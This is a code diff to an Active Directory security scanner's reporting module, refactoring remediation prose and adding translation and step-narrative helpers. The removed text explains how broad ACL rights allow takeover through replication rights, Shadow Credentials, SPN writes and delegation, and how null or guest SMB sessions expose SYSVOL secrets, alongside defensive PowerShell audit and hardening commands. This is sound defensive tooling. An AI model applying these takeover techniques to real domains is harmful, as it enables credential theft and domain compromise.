-                "Full control over the domain object carries the write needed to grant the two "
-                "directory-replication rights (DS-Replication-Get-Changes and "
-                "DS-Replication-Get-Changes-All) that authorise a replication of every secret in "
-                "the directory, krbtgt included, so leaving the ACE in place restores full domain "
-                "compromise: which is why narrowing it is the fix and auditing it is not."
-            ),
-            "acl_scoped_grant_example": (
-                "Use the Delegation of Control wizard to grant only the specific administrative "
-                "task genuinely required on the domain object, never full control."
-            ),
-            "acl_inheritance_hardening": (
-                "Keep ordinary delegation off the domain head and the Domain Controllers "
-                "organisational unit, so a future broad grant cannot reach the domain object by "
-                "inheritance."
-            ),
-            "genericwrite_attr_rationale": (
-                "GenericWrite over the domain object is a takeover because it lets the holder "
-                "write the directory-replication rights (DS-Replication-Get-Changes and "
-                "-Get-Changes-All) that authorise a replication of every secret. Grant only the "
-                "specific administrative task genuinely required, never a broad write."
-            ),
-            "genericwrite_written_check": (
-                "Clear anything already written through the ACE before removing it, or the "
-                f'takeover survives the fix. Read the domain ACL: `(Get-Acl "AD:\\{dn}").Access | '
-                "Where-Object { $_.ObjectType -in "
-                "'1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' }` "
-                "(the two GUIDs are the Get-Changes and Get-Changes-All replication rights); "
-                "anything granted to a principal other than Domain Admins, Enterprise Admins, "
-                f'Domain Controllers or SYSTEM should be removed with `dsacls "{dn}" /R '
-                '"<principal>"`.'
-            ),
-            "genericwrite_residue_sweep": (
-                "Sweep for the same exposure elsewhere: "
-                f'`(Get-Acl "AD:\\{dn}").Access | Where-Object {{ $_.ActiveDirectoryRights -match '
-                "'GenericAll|WriteDacl|GenericWrite' -and $_.AccessControlType -eq 'Allow' }` "
-                "lists every principal that can write the domain object; anything other than "
-                "Domain Admins, Enterprise Admins or SYSTEM is the same finding under a different "
-                "principal."
-            ),
-            "genericwrite_audit": (
-                "Audit the change: Event ID 5136 records the modified access control list and "
-                "Event ID 4662 records the directory-replication access itself. Both require DS "
-                "Access auditing to be enabled on the container."
-            ),
-        }
-    if cls == "user":
-        return {
-            "acl_full_control_rationale": (
-                "GenericAll carries password reset, key-credential write (Shadow Credentials), "
-                "servicePrincipalName write and script-path write in one ACE, so any one of them "
-                "left in place restores the takeover: which is why narrowing it is the fix and "
-                "auditing it is not."
-            ),
-            "acl_scoped_grant_example": (
-                "Use the Delegation of Control wizard, or a scoped ACE such as "
-                f'{scoped}<helpdeskGroup>:CA;Reset Password"` when password reset is genuinely '
-                "required."
-            ),
-            "acl_inheritance_hardening": (
-                f"Add {target} to Protected Users, and keep Tier 0 accounts out of the "
-                "organisational units that ordinary delegation applies to, so a future broad "
-                "grant cannot reach them by inheritance."
-            ),
-            "genericwrite_attr_rationale": (
-                "GenericWrite is a takeover because three of the attributes it covers each hand "
-                "over the account on their own: msDS-KeyCredentialLink (a certificate the account "
-                "can then authenticate with), servicePrincipalName (which exposes the account's "
-                "password hash to offline cracking), and msDS-AllowedToActOnBehalfOfOtherIdentity "
-                "(which lets another host impersonate any user to this one). A scoped grant such "
-                f'as {scoped}<group>:WP;description"` gives the delegation its attribute and none '
-                "of those."
-            ),
-            "genericwrite_written_check": (
-                "Clear anything already written through the ACE before removing it, or the "
-                f"takeover survives the fix. Check the three attributes on {target}: `Get-ADObject "
-                f'"{dn}" -Properties msDS-KeyCredentialLink, servicePrincipalName, '
-                "msDS-AllowedToActOnBehalfOfOtherIdentity`. A key credential nobody deliberately "
-                "enrolled, an unexpected service principal name, or a populated delegation "
-                f'attribute should be cleared with `Set-ADObject "{dn}" -Clear <attribute>`.'
-            ),
-            "genericwrite_residue_sweep": (
-                "Sweep for the same exposure elsewhere: "
-                "`Get-ADObject -LDAPFilter '(msDS-KeyCredentialLink=*)' -Properties "
-                "msDS-KeyCredentialLink | Select-Object DistinguishedName` lists every object "
-                "carrying a key credential, which on a domain that does not use Windows Hello for "
-                "Business should be close to empty."
-            ),
-            "genericwrite_audit": (
-                "Audit the change: Event ID 5136 records the modified access control list and any "
-                "subsequent write to msDS-KeyCredentialLink or servicePrincipalName on the "
-                "object. It requires DS Access auditing to be enabled on the container."
-            ),
-        }
-    # Unknown object class — describe every avenue honestly, assert no single class.
-    return {
-        "acl_full_control_rationale": (
-            "Full control in one ACE carries the object's most sensitive writes: for a group "
-            "adding members, for a user a password reset / Shadow Credentials / "
-            "servicePrincipalName, for a computer Shadow Credentials or resource-based "
-            "constrained delegation, for the domain object the replication rights that authorise "
-            "a replication of every secret. Leaving any one of them in place restores the "
-            "takeover, which is why narrowing it to the exact delegation needed is the fix and "
-            "auditing it is not."
-        ),
-        "acl_scoped_grant_example": (
-            "Use the Delegation of Control wizard, or a scoped, attribute-level ACE, so only the "
-            "specific delegation the principal needs is granted, never full control."
-        ),
-        "acl_inheritance_hardening": (
-            f"Keep {target} out of the organisational units that ordinary delegation applies to, "
-            "so a future broad grant cannot reach it by inheritance."
-        ),
-        "genericwrite_attr_rationale": (
-            "GenericWrite is a takeover because the attributes it covers depend on the object's "
-            "class: the `member` attribute for a group, msDS-KeyCredentialLink / "
-            "servicePrincipalName / msDS-AllowedToActOnBehalfOfOtherIdentity for a user or "
-            "computer, the replication rights for the domain object. Several of them hand "
-            "over the object on their own. Grant only the specific attribute the delegation "
-            "needs, never a broad write."
-        ),
-        "genericwrite_written_check": (
-            "Clear anything already written through the ACE before removing it, or the takeover "
-            f"survives the fix. Read the writable attributes on {target} appropriate to its object "
-            "class (group membership, or the key-credential / servicePrincipalName / delegation "
-            "attributes for an account) and clear any value that was not deliberately set with "
-            f'`Set-ADObject "{dn}" -Clear <attribute>`.'
-        ),
-        "genericwrite_residue_sweep": (
-            "Sweep for the same exposure elsewhere: "
-            f'`(Get-Acl "AD:\\{dn}").Access | Where-Object {{ $_.ActiveDirectoryRights -match '
-            "'GenericWrite|WriteProperty|GenericAll' -and $_.AccessControlType -eq 'Allow' }` "
-            "lists every principal that can write this object; anything other than Domain Admins, "
-            "Enterprise Admins or SYSTEM is the same finding under a different principal."
-        ),
-        "genericwrite_audit": (
-            "Audit the change: Event ID 5136 records the modified access control list on the "
-            "object. It requires DS Access auditing to be enabled on the container."
-        ),
-    }
+    return _prose.acl_remediation_fragments(
+        cls, target=target, target_dn=target_dn, netbios_domain=netbios_domain
+    )
 
 
 #: Identifier placeholders that land in COMMAND tokens and may contain whitespace
@@ -10189,26 +11466,12 @@ def _gpp_access_clause(details: dict[str, Any], *, source: str, target: str) -> 
     The bind kind (null vs guest) is read from the shared ``unauthenticated_
     reach`` SSOT so the clause never hardcodes "null session" for a guest read.
     """
-    if notes_are_unauthenticated_reachable(details):
-        share = _first_share_name(details)
-        where = f"the {share} share" if share else "a non-standard SMB share"
-        if reached_via_from_notes(details) == REACHED_VIA_GUEST_SESSION:
-            return (
-                "Normally SYSVOL needs an authenticated domain user to read, but "
-                f"here the file sat on {where}, reachable over an SMB guest "
-                "session that required no real domain credential, so the value "
-                f"stored for {target} was recovered with no account at all."
-            )
-        return (
-            "Normally SYSVOL needs an authenticated domain user to read, but "
-            f"here the file sat on {where}, exposed to an anonymous SMB null "
-            f"session, so the value stored for {target} was recovered before any "
-            "authentication, with no credential at all."
-        )
-    return (
-        "SYSVOL is readable by every authenticated domain user by design, so "
-        f"any account with domain credentials, in this path {source}, can "
-        f"retrieve and decrypt the value stored for {target}."
+    return _prose.gpp_access_clause(
+        unauthenticated=notes_are_unauthenticated_reachable(details),
+        guest=reached_via_from_notes(details) == REACHED_VIA_GUEST_SESSION,
+        share=_first_share_name(details),
+        source=source,
+        target=target,
     )
 
 
@@ -10241,40 +11504,21 @@ def _share_secret_access_clause(
     # "authenticated as X" is true whether the secret belonged to X or merely
     # matched it.
     verified_via = str(details.get("verified_via") or "").strip().lower()
-    sprayed = verified_via == "spraying" or bool(details.get("spray_type"))
-    confirm = (
-        f"was confirmed against {target} by spraying it"
-        if sprayed
-        else f"authenticated as {target}"
-    )
-    if notes_are_unauthenticated_reachable(details):
-        share = _first_share_name(details)
-        where = f"the {share} share" if share else "a network share"
-        if reached_via_from_notes(details) == REACHED_VIA_GUEST_SESSION:
-            return (
-                f"The file sat on {where}, reachable over an SMB guest "
-                "session: an unknown username with a blank password that the "
-                f"target mapped to the built-in Guest account, so a password read "
-                f"there with no valid domain credential {confirm}."
-            )
-        return (
-            f"The file sat on {where}, reachable over an anonymous SMB null "
-            "session, so a password read there before any authentication, with "
-            f"no credential at all, {confirm}."
-        )
-    return (
-        f"{source} located the file while browsing SMB shares it already had "
-        f"authenticated access to, and the password read there {confirm}, "
-        "readable to any account holding the same share permission."
+    matched_offline = verified_via == "offline_credential_match"
+    sprayed = not matched_offline and (verified_via == "spraying" or bool(details.get("spray_type")))
+    return _prose.share_secret_access_clause(
+        unauthenticated=notes_are_unauthenticated_reachable(details),
+        guest=reached_via_from_notes(details) == REACHED_VIA_GUEST_SESSION,
+        share=_first_share_name(details),
+        sprayed=sprayed,
+        matched_offline=matched_offline,
+        source=source,
+        target=target,
     )
 
 
 def _share_secret_rotation_bullet(target: str) -> str:
-    return (
-        f"Rotate {target} immediately and treat it as compromised: it was "
-        "exposed for an unknown length of time with no way to confirm who "
-        "else read it."
-    )
+    return _prose.share_secret_rotation_bullet(target)
 
 
 def _authorized_group_placeholder(netbios_domain: str) -> str:
@@ -10324,116 +11568,13 @@ def _share_secret_remediation_clauses(
     cannot know, so it stays a fill-in on the assessed directory's own flat
     name (see :func:`_authorized_group_placeholder`).
     """
-    share = _first_share_name(details)
-    authorized_group = _authorized_group_placeholder(netbios_domain)
-    share_ref = f"the {share} share" if share else "the affected share"
-    remove_bullet = (
-        f"Remove the credential-bearing file from {share_ref}, or replace it "
-        "with a version that carries no secret, once the access path below "
-        "is closed."
+    return _prose.share_secret_remediation_bullets(
+        unauthenticated=notes_are_unauthenticated_reachable(details),
+        guest=reached_via_from_notes(details) == REACHED_VIA_GUEST_SESSION,
+        share=_first_share_name(details),
+        authorized_group=_authorized_group_placeholder(netbios_domain),
+        target=target,
     )
-    rotate_bullet = _share_secret_rotation_bullet(target)
-    if notes_are_unauthenticated_reachable(details):
-        if reached_via_from_notes(details) == REACHED_VIA_GUEST_SESSION:
-            if share:
-                access_bullet = (
-                    f"Remove the credential-less grant on {share_ref}: run "
-                    f"Get-SmbShareAccess -Name '{share}' to list the "
-                    "current grantees, then revoke both broad entries with "
-                    f"Revoke-SmbShareAccess -Name '{share}' -AccountName "
-                    f"'Everyone' -Force and Revoke-SmbShareAccess -Name "
-                    f"'{share}' -AccountName 'Guest' -Force (repeat for "
-                    "'Guests' if that group carries the grant instead), so "
-                    "neither principal keeps read. Apply the same removal "
-                    "on the underlying NTFS folder: "
-                    f"$Path = (Get-SmbShare -Name '{share}').Path; "
-                    "icacls $Path /remove:g Everyone; icacls $Path "
-                    "/remove:g Guest; Get-Acl $Path | Format-List, "
-                    "confirming that neither Everyone nor Guest/Guests "
-                    "remains on either ACL."
-                )
-            else:
-                access_bullet = (
-                    "Remove the credential-less grant on the affected "
-                    "share: revoke both the 'Everyone' and the 'Guest' (or "
-                    "'Guests') entries from the share ACL with "
-                    "Revoke-SmbShareAccess, and from the underlying NTFS "
-                    "folder's DACL with icacls /remove:g, since either one "
-                    "left in place still lets the guest logon through. "
-                    "Confirm with Get-SmbShareAccess and Get-Acl that "
-                    "neither principal remains on either ACL."
-                )
-            account_bullet = (
-                "Disable the built-in Guest account so guest logon cannot "
-                "be used as a workaround for the removed grant: "
-                "Get-LocalUser -Name Guest | Disable-LocalUser, then "
-                "confirm with Get-LocalUser -Name Guest that Enabled reads "
-                "False."
-            )
-            return access_bullet, account_bullet, remove_bullet, rotate_bullet
-        access_bullet = (
-            "Close the null-session read at the server, not the individual "
-            "share: set the registry value HKLM:\\SYSTEM\\"
-            "CurrentControlSet\\Services\\LanmanServer\\Parameters\\"
-            "RestrictNullSessAccess to 1 with Set-ItemProperty, and remove "
-            f"{share or 'this share'}'s name from the NullSessionShares "
-            "multi-string value under the same key. Where "
-            "HKLM:\\SYSTEM\\CurrentControlSet\\Control\\Lsa\\"
-            "EveryoneIncludesAnonymous is enabled, set it back to 0 as "
-            "well, then confirm with Get-SmbServerConfiguration | "
-            "Select-Object RestrictNullSessAccess."
-        )
-        if share:
-            account_bullet = (
-                f"If {share_ref} is not required for unauthenticated "
-                f"access, remove it entirely with Remove-SmbShare -Name "
-                f"'{share}' -Force; where it must remain reachable, "
-                f"restrict it to named accounts with Grant-SmbShareAccess "
-                f"-Name '{share}' -AccountName {authorized_group} "
-                "-AccessRight Read -Force after revoking the broad grant, "
-                "substituting the group that needs it for the fill-in."
-            )
-        else:
-            account_bullet = (
-                "If the affected share is not required for unauthenticated "
-                "access, remove it entirely with Remove-SmbShare; where it "
-                "must remain reachable, restrict it to named accounts with "
-                "Grant-SmbShareAccess after revoking the broad grant."
-            )
-        return access_bullet, account_bullet, remove_bullet, rotate_bullet
-    if share:
-        access_bullet = (
-            f"Restrict {share_ref} to the accounts that actually need it: "
-            f"review the current grants with Get-SmbShareAccess -Name "
-            f"'{share}', revoke the broad grant with Revoke-SmbShareAccess "
-            f"-Name '{share}' -AccountName 'Everyone' -Force (and "
-            "'Authenticated Users' if present), then grant only the "
-            f"specific group that needs it with Grant-SmbShareAccess -Name "
-            f"'{share}' -AccountName {authorized_group} -AccessRight "
-            "Read -Force, substituting that group for the fill-in."
-        )
-        account_bullet = (
-            "Apply the matching restriction on the underlying NTFS "
-            f"folder: $Path = (Get-SmbShare -Name '{share}').Path; icacls "
-            "$Path /remove:g Everyone; then grant read to the same named "
-            "group on that path, and confirm with Get-Acl $Path that only "
-            "the intended accounts remain."
-        )
-    else:
-        access_bullet = (
-            "Restrict the affected share to the accounts that actually "
-            "need it: review the current grants with Get-SmbShareAccess, "
-            "revoke the broad grant to Everyone (and Authenticated Users, "
-            "if present) with Revoke-SmbShareAccess, then grant only the "
-            "specific group that needs it with Grant-SmbShareAccess."
-        )
-        account_bullet = (
-            "Apply the matching restriction on the underlying NTFS folder "
-            "with icacls, removing the broad Everyone grant and adding "
-            "read for the same named group, then confirm with Get-Acl "
-            "that only the intended accounts remain."
-        )
-    return access_bullet, account_bullet, remove_bullet, rotate_bullet
 
 
 #: Groups every domain account belongs to: any account, the scan's own included,
@@ -10481,8 +11622,84 @@ def _executing_principal_value(
 executing_principal_value = _executing_principal_value
 
 
+#: Relations whose authored prose and commands mean "the computer the technique
+#: ran on" by ``{target}``. On a domain controller their step targets the
+#: domain's built-in Administrators and the computer travels in the notes, so
+#: the placeholders are filled from the notes, never from the target node.
+_HOST_NAMED_RELATIONS: frozenset[str] = frozenset(
+    {
+        "gpoimmediatetask",
+        "mssqlseimpersonateescalation",
+        "mssqltokentheftescalation",
+    }
+)
+
+
+def _step_with_host_as_target(step: dict[str, Any]) -> dict[str, Any]:
+    """``step`` with the host of its notes standing in as its target, when it has one.
+
+    Only for :data:`_HOST_NAMED_RELATIONS`, and only when the step carries a
+    host that is not its target node (``_step_host_label``). The narrative, the
+    verify and remediation commands and every identity placeholder then name the
+    computer (label, sAMAccountName, DNS name, DN), the way an AD CS step keeps
+    its template and CA when its target is a group. Any other step is returned
+    as is.
+    """
+    details = step.get("details") if isinstance(step.get("details"), dict) else {}
+    relation = str(step.get("action") or step.get("relation") or step.get("type") or "")
+    key = "".join(ch for ch in relation.lower() if ch.isalnum())
+    if key not in _HOST_NAMED_RELATIONS or not _step_host_label(step):
+        return step
+    host_label = str(details.get("target_host") or "").strip()
+    rehomed = dict(details)
+    rehomed["to"] = host_label
+    rehomed["target_label"] = host_label
+    rehomed["target_kind"] = "Computer"
+    rehomed["target_dn"] = str(details.get("target_host_dn") or "").strip()
+    rehomed["target_samaccountname"] = str(
+        details.get("target_host_samaccountname") or ""
+    ).strip()
+    rehomed["target_dnshostname"] = str(details.get("target_host_dnshostname") or "").strip()
+    rehomed.pop("display_to", None)
+    rehomed.pop("target_sid", None)
+    return {**step, "details": rehomed, "to": host_label, "target": host_label}
+
+
+def _adcs_marked_templates_for_step(step: dict[str, Any], details: Any) -> str:
+    """The step's templates marked with authority and instance state, or ``""``."""
+    try:
+        from adscan_core.reporting.adcs_step_instances import (  # noqa: PLC0415
+            finding_step_instances,
+            marked_template_names,
+        )
+
+        notes = dict(details) if isinstance(details, Mapping) else {}
+        if not notes.get("status"):
+            notes["status"] = step.get("status") or ""
+        from adscan_core.reporting.i18n import format_list  # noqa: PLC0415
+
+        marked = marked_template_names(finding_step_instances(notes))
+        return format_list(marked) if len(marked) > 1 else ""
+    except Exception as exc:  # noqa: BLE001 - the plain names still read correctly
+        from adscan_core import telemetry  # noqa: PLC0415
+        from adscan_core.rich_output import print_exception  # noqa: PLC0415
+
+        telemetry.capture_exception(exc)
+        print_exception(exception=exc)
+        return ""
+
+
+def _prose_placeholders(placeholders: dict[str, str]) -> dict[str, str]:
+    """Placeholders for client PROSE: ``{template}`` names each instance and its state."""
+    marked = placeholders.get("template_marked") or ""
+    if not marked:
+        return placeholders
+    return {**placeholders, "template": marked}
+
+
 def _extract_step_placeholders(step: dict[str, Any]) -> dict[str, str]:
     """Extract placeholder values from a raw attack-path step dict."""
+    step = _step_with_host_as_target(step)
     details = step.get("details") if isinstance(step.get("details"), dict) else {}
 
     def _get_display(
@@ -10554,9 +11771,9 @@ def _extract_step_placeholders(step: dict[str, Any]) -> dict[str, str]:
     except Exception:  # pragma: no cover - humanization is best-effort
         pass
     if not source:
-        source = "the source principal"
+        source = _prose.source_fallback()
     if not target:
-        target = "the target object"
+        target = _prose.target_fallback()
 
     # A host-scoped step (a credential dump, a borrowed session) is drawn
     # ``user -> user`` when it acts on a signed-in account's material, so its
@@ -10634,7 +11851,7 @@ def _extract_step_placeholders(step: dict[str, Any]) -> dict[str, str]:
             # Honest: ADscan did not identify which member acted, and every
             # member could have. Naming the collective in the acting slot would
             # claim a group acted on its own member.
-            actor = f"a member of {source}"
+            actor = _prose.member_of(source)
     except Exception:  # pragma: no cover - actor resolution is best-effort
         actor = source
 
@@ -10671,6 +11888,11 @@ def _extract_step_placeholders(step: dict[str, Any]) -> dict[str, str]:
             tmpl = details.get("template")
             if isinstance(tmpl, str):
                 template = tmpl.strip()
+    # The same templates for PROSE: each with the authority it is published on
+    # and its state as an instance of this step (proven, same configuration, not
+    # verified), from the ONE reader of AD CS step instances. Commands keep the
+    # plain {template}: a client pastes them, so they name the object only.
+    template_marked = _adcs_marked_templates_for_step(step, details) if template else ""
 
     # MSSQL linked-server identity switch — the mapped remote login the SQL
     # session runs as on the target instance (from the edge notes spread into
@@ -10747,17 +11969,10 @@ def _extract_step_placeholders(step: dict[str, Any]) -> dict[str, str]:
     # it afterward). Carried from the overlay notes into details. Always resolves
     # to a non-empty client-safe clause so the template never leaks a literal
     # placeholder; degrades to a neutral phrase when the state is unknown.
-    if isinstance(details, dict) and details.get("xp_cmdshell_already_enabled"):
-        xp_cmdshell_plan = (
-            "xp_cmdshell is already enabled on the host, so commands run directly"
-        )
-    elif isinstance(details, dict) and details.get("requires_enable"):
-        xp_cmdshell_plan = (
-            "the attacker enables xp_cmdshell (and disables it again afterward), "
-            "then runs commands"
-        )
-    else:
-        xp_cmdshell_plan = "commands run through the SQL Server service"
+    xp_cmdshell_plan = _prose.xp_cmdshell_plan(
+        already_enabled=isinstance(details, dict) and bool(details.get("xp_cmdshell_already_enabled")),
+        requires_enable=isinstance(details, dict) and bool(details.get("requires_enable")),
+    )
 
     # The GPP narrative's access clause is honest about WHO could read the
     # SYSVOL file: for a read proven over an unauthenticated null/guest session
@@ -10973,8 +12188,8 @@ def _extract_step_placeholders(step: dict[str, Any]) -> dict[str, str]:
         # The ACTING principal (see the {actor} block above). Equals {source}
         # whenever the source already names one individual.
         "actor": actor,
-        "source_type": _typed_object_noun(source_object_class, source),
-        "target_type": _typed_object_noun(target_object_class, target),
+        "source_type": _prose.object_noun(_typed_object_noun(source_object_class, source)),
+        "target_type": _prose.object_noun(_typed_object_noun(target_object_class, target)),
         # Object-class-aware ACL-abuse fragments (see _acl_abuse_prose / block).
         "acl_abuse_clause": acl_abuse_clause,
         "acl_abuse_short": acl_abuse_short,
@@ -10995,10 +12210,11 @@ def _extract_step_placeholders(step: dict[str, Any]) -> dict[str, str]:
         "share_secret_rotation": share_secret_rotation,
         # Degrade to a neutral phrase so an ADCS step remediation never renders a
         # blank "on template , ..." slot when the name could not be resolved.
-        "template": template or "the affected certificate template",
+        "template": template or _prose.template_fallback(),
+        "template_marked": template_marked,
         "relation": relation_label,
-        "execution_identity": execution_identity or "the SQL Server service account",
-        "connecting_login": connecting_login or "the connecting login",
+        "execution_identity": execution_identity or _prose.execution_identity_fallback(),
+        "connecting_login": connecting_login or _prose.connecting_login_fallback(),
         "xp_cmdshell_plan": xp_cmdshell_plan,
         # Degrade to the literal angle-bracket token when the seam had no value,
         # so the verify command is still valid and copyable (never "None").
@@ -11132,7 +12348,137 @@ def lead_sentence(text: str) -> str:
     return stripped
 
 
+# ── Report language: the step catalog's translation overlays ────────────────
+# Every render function below merges the overlay of the active report language
+# into the entry BEFORE any placeholder is substituted
+# (``adscan_core.reporting.i18n.catalog_overlay``), so a translated sentence
+# names the step's real principals exactly as the English one does. With no
+# language scope open (the scan writers, the web backend) nothing changes.
+
+_STEP_OVERLAY_CATALOG = "attack_step_catalog"
+
+
+def _step_overlay_packages() -> dict[str, Any]:
+    """Language code to its overlay package of this catalog.
+
+    Static imports inside the function, so every build carries the overlays and
+    the catalog imports without them. A new language adds one line.
+    """
+    import adscan_internal.services.attack_step_catalog_es as attack_step_catalog_es  # noqa: PLC0415
+    import adscan_internal.services.attack_step_catalog_zh_tw as attack_step_catalog_zh_tw  # noqa: PLC0415
+
+    return {"es": attack_step_catalog_es, "zh-TW": attack_step_catalog_zh_tw}
+
+
+def step_translatable_source(entry: AttackStepCatalogEntry) -> dict[str, Any]:
+    """The English source of one entry's translatable prose, as the overlay mirrors it.
+
+    Flat on purpose: the narratives and per-edge remediation, the authored
+    verification block's ``verify`` / ``exploit`` / ``references`` and the
+    entry's own ``description`` / ``remediation_effort`` live in three places
+    in this module, and their translations in three dicts of a chunk module.
+    """
+    source: dict[str, Any] = {
+        "long": entry.narrative_template,
+        "short": entry.short_narrative_template,
+        "remediation": entry.remediation_steps,
+        "description": entry.description,
+        "remediation_effort": entry.remediation_effort,
+    }
+    if isinstance(entry.verification, dict):
+        for kind in ("verify", "exploit", "references"):
+            if kind in entry.verification:
+                source[kind] = entry.verification[kind]
+    return source
+
+
+def localized_step_entry(
+    entry: AttackStepCatalogEntry, lang: str | None = None
+) -> AttackStepCatalogEntry:
+    """``entry`` with the translation of ``lang`` (default: the active language) merged.
+
+    Only prose changes: every command, URL, platform and builder marker of the
+    verification block stays the English one. The source language returns
+    ``entry`` itself.
+
+    Raises:
+        ValueError: ``lang`` is not a registered report language.
+    """
+    from adscan_core.reporting.i18n.catalog_overlay import localize_entry  # noqa: PLC0415
+
+    source = step_translatable_source(entry)
+    merged = localize_entry(_STEP_OVERLAY_CATALOG, entry.relation, source, lang)
+    if merged is source:
+        return entry
+    verification = entry.verification
+    if isinstance(verification, dict):
+        verification = {
+            **verification,
+            **{kind: merged[kind] for kind in ("verify", "exploit", "references") if kind in verification},
+        }
+    return replace(
+        entry,
+        narrative_template=merged["long"],
+        short_narrative_template=merged["short"],
+        remediation_steps=tuple(merged["remediation"]),
+        description=merged["description"],
+        remediation_effort=merged["remediation_effort"],
+        verification=verification,
+    )
+
+
+def _localized_step_entry_for(relation: str) -> AttackStepCatalogEntry | None:
+    """The catalog entry for a relation, in the active report language."""
+    entry = get_attack_step_entry(relation)
+    return localized_step_entry(entry) if entry is not None else None
+
+
+#: A ``{name}`` slot in a narrative or remediation template. Anything else in
+#: braces (a PowerShell script block, a hashtable, a filter) is literal text.
+_STEP_TEMPLATE_SLOT = re.compile(r"\{([A-Za-z_][A-Za-z0-9_]*)\}")
+
+
+def fill_step_template(template: str, placeholders: Mapping[str, str]) -> str:
+    """Fill the ``{name}`` slots of a narrative or remediation template.
+
+    The one substitution every step template goes through. It replaces only the
+    slots ``placeholders`` names and leaves every other brace as written, so an
+    author types a PowerShell block (``Where-Object { $_.Name }``, ``@{...}``)
+    exactly as the client runs it, never doubled. ``str.format`` read those
+    blocks as fields, raised, and the line only rendered through a fallback;
+    the verify and exploit commands already substitute this way. One pass, so
+    a value that itself carries braces is never substituted again. Locked by
+    ``tests/unit/services/test_step_template_slots.py``.
+    """
+    # The spacing around a filled value is the language's rule, applied in one
+    # place: a slot a Chinese fragment fills takes no space on its Han side.
+    return fill_slots(template, _STEP_TEMPLATE_SLOT, placeholders)
+
+
 def render_step_narrative(
+    step: dict[str, Any],
+    *,
+    short: bool = False,
+) -> str:
+    """The step's narrative, followed by who ran it on this route when that is known.
+
+    The technique prose comes from :func:`_render_step_technique_narrative`.
+    When this route's own record of the step names an impersonated account or
+    an account ADscan created (:func:`render_step_actor`), that sentence closes
+    the narrative, in the long and the short form alike, so the report, the
+    LITE report and the writeup all say who acted. A step with no narrative
+    stays empty: the caller's fallback decides its prose.
+    """
+    narrative = _render_step_technique_narrative(step, short=short)
+    if not narrative:
+        return narrative
+    actor = render_step_actor(step) if isinstance(step, dict) else ""
+    if not actor or actor in narrative:
+        return narrative
+    return join_sentences((narrative.rstrip(), actor))
+
+
+def _render_step_technique_narrative(
     step: dict[str, Any],
     *,
     short: bool = False,
@@ -11165,9 +12511,15 @@ def render_step_narrative(
     if not isinstance(step, dict):
         return ""
     relation_raw = step.get("action") or step.get("relation") or step.get("type") or ""
-    entry = get_attack_step_entry(str(relation_raw))
+    entry = _localized_step_entry_for(str(relation_raw))
     if entry is None:
         return ""
+    reach_sentence = _gpo_reach_step_sentence(step, str(relation_raw))
+    if reach_sentence:
+        # A writable GPO's step states its FULL reach, short and long alike: the
+        # route shows one computer, and without the total a reader would infer
+        # the GPO reaches only that one.
+        return reach_sentence
     derive_from_long = False
     if short:
         tmpl = entry.short_narrative_template
@@ -11178,19 +12530,90 @@ def render_step_narrative(
         tmpl = entry.narrative_template
     if not tmpl:
         return ""
-    placeholders = _extract_step_placeholders(step)
-    try:
-        rendered = tmpl.format(**placeholders)
-    except (KeyError, IndexError):
-        # Missing placeholder — return template with as many substitutions as possible.
-        rendered = tmpl
-        for k, v in placeholders.items():
-            rendered = rendered.replace("{" + k + "}", v)
-    rendered = collapse_template_fallback(rendered)
+    placeholders = _prose_placeholders(_extract_step_placeholders(step))
+    rendered = collapse_template_fallback(fill_step_template(tmpl, placeholders))
     # Derive the one-liner only after substitution: a placeholder can itself
     # contain a period (a hostname, an FQDN), so the sentence boundary is only
     # knowable once the real names are in place.
     return lead_sentence(rendered) if derive_from_long else rendered
+
+
+def _gpo_reach_step_sentence(step: dict[str, Any], relation_raw: str) -> str:
+    """The full-reach sentence of a ``GPOImmediateTask`` step, or ``""``.
+
+    Read from the language-neutral view the reach edge carries in its notes
+    (folded into the step's ``details``) and rendered now, in the report's
+    language, through the shared SSOT
+    (:mod:`adscan_core.reporting.gpo_reach_presentation`). ``""`` for any other
+    relation or a step that carries no reach, so those render exactly as before.
+    """
+    from adscan_core.reporting.gpo_reach_presentation import (  # noqa: PLC0415
+        GPO_REACH_RELATION,
+        gpo_reach_sentence_from_view,
+        reach_view_from_details,
+    )
+
+    if str(relation_raw or "").strip().lower().replace("_", "") != GPO_REACH_RELATION:
+        return ""
+    details = step.get("details") if isinstance(step.get("details"), dict) else {}
+    view = reach_view_from_details(details)
+    if view is None:
+        return ""
+    placeholders = _extract_step_placeholders(step)
+    return gpo_reach_sentence_from_view(
+        view,
+        gpo_label=placeholders.get("source", ""),
+        target_label=_step_host_label(step) or placeholders.get("target", ""),
+    )
+
+
+def render_step_actor(step: dict[str, Any]) -> str:
+    """One sentence saying who ran this step ON THIS ROUTE, or "".
+
+    Read from the route's own record of the step (``details["acted_as"]``,
+    stamped per route), never from the shared edge notes, which the last route
+    to run overwrites. Worded once for the report and the web by
+    ``adscan_core.reporting.route_step_actor.route_step_actor_note``.
+    """
+    from adscan_core.reporting.route_step_actor import (  # noqa: PLC0415
+        route_step_actor_note,
+    )
+
+    details = step.get("details") if isinstance(step, dict) else None
+    return route_step_actor_note(details if isinstance(details, dict) else None)
+
+
+def _step_host_label(step: dict[str, Any]) -> str:
+    """The computer a step RUNS ON when that is not its target node, else "".
+
+    A step whose target is a group keeps the host in its notes, the way an AD CS
+    step keeps its template and CA: a GPO immediate task on a domain controller
+    and an MSSQL SYSTEM escalation there target the domain's Administrators and
+    carry ``target_host`` (label), ``target_host_samaccountname``,
+    ``target_host_dnshostname`` and ``target_host_dn``. Prose that names "the
+    computer" reads it from here, never from the target node. Humanized through
+    the principal SSOT like every other name in client prose.
+    """
+    details = step.get("details") if isinstance(step.get("details"), dict) else {}
+    label = str(details.get("target_host") or "").strip()
+    if not label:
+        return ""
+    target_label = str(details.get("to") or details.get("target_label") or "").strip()
+    if target_label and target_label.casefold() == label.casefold():
+        return ""
+    try:
+        from adscan_core.reporting.principal_display import (  # noqa: PLC0415
+            humanize_principal_for_prose,
+        )
+
+        return humanize_principal_for_prose(
+            label=label,
+            samaccountname=str(details.get("target_host_samaccountname") or "").strip(),
+            kind="Computer",
+            report_domain=str(details.get("domain") or "").strip(),
+        )
+    except Exception:  # noqa: BLE001 - a label never breaks a render
+        return label.split("@", 1)[0].lower()
 
 
 #: The prose fallback ``{template}`` takes when the step carries no template
@@ -11198,11 +12621,20 @@ def render_step_narrative(
 #: fallback in verbatim printed "certificate template the affected certificate
 #: template" on the web's attack-step card and in the report.
 _TEMPLATE_FALLBACK = "the affected certificate template"
-_DOUBLED_TEMPLATE_FALLBACK = re.compile(
